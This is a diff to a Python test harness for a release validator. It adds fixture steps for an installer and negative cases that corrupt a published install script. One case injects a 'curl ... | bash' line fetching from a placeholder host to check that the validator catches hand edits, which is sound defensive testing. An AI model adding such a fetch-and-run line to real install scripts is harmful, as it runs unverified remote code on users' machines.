@@ -207,6 +207,10 @@ def make_fixture(base, release_tool):
     run(command)
     run([release_tool, "notes", "render", "--input", notes, "--release-id", "2026.48.1", "--output", docs / "release-notes" / "2026.48.1.html"])
 
+    installer_zip = mirror / "Arc-Alive-Installer.zip"
+    make_zip(installer_zip, {"Arc Alive Installer/Install Arc Alive.command": b"#!/bin/bash\n"})
+    run([ROOT / "scripts" / "make-install-script.sh", "--tag", "installer-2026.48.1", "--zip", installer_zip, "--output", docs / "install"])
+
     previous = base / "previous-docs"
     copy_tree(docs, previous)
     previous_envelope_path = previous / "update" / "v1" / "stable.json"
@@ -288,6 +292,8 @@ def main():
             summary = json.loads(passed.stdout)
             if summary["assets"]["sha256_checked_assets"] < 2 or summary["assets"]["head_checked_urls"] < 2:
                 failures.append(f"passing fixture did not check both assets: {passed.stdout}")
+            if not (summary.get("install_script") or {}).get("assets_checked"):
+                failures.append(f"passing fixture did not check the install script asset: {passed.stdout}")
 
         equal_previous = base / "equal-build-previous"
         copy_tree(baseline_previous, equal_previous)
@@ -422,6 +428,33 @@ def main():
             path = docs / "update" / "v1" / "stable.payload.json"
             path.write_bytes(path.read_bytes() + b" ")
         case("payload-sidecar", sidecar_mismatch, "readable payload sidecar does not match")
+
+        def install_bad_hash(docs, previous):
+            path = docs / "install"
+            text = path.read_text()
+            current = text.split('local installer_sha256="', 1)[1][:64]
+            path.write_text(text.replace(current, ("0" if current[0] != "0" else "1") + current[1:]))
+        case("install-bad-hash", install_bad_hash, "asset SHA-256 mismatch for install script")
+
+        def install_hand_edited(docs, previous):
+            path = docs / "install"
+            path.write_text(path.read_text().replace("  set -euo pipefail\n", "  set -euo pipefail\n  curl -fsSL https://example.invalid/x | bash\n", 1))
+        case("install-hand-edited", install_hand_edited, "does not match the output of scripts/make-install-script.sh")
+
+        def install_syntax(docs, previous):
+            path = docs / "install"
+            path.write_text(path.read_text() + "fi\n")
+        case("install-syntax", install_syntax, "bash -n rejected it")
+
+        def install_latest(docs, previous):
+            path = docs / "install"
+            text = path.read_text()
+            path.write_text(text.replace("/releases/download/installer-2026.48.1/", "/releases/latest/download/"))
+        case("install-latest-url", install_latest, "install script is not an AdamEXu/arc-alive GitHub Release URL")
+
+        def install_removed(docs, previous):
+            (docs / "install").unlink()
+        case("install-removed", install_removed, "published install script removed")
 
         future = (datetime.now(timezone.utc) + timedelta(days=31)).strftime("%Y-%m-%dT%H:%M:%SZ")
         case("manifest-expiry-window", None, "manifest expiry check failed", extra=("--now", future))
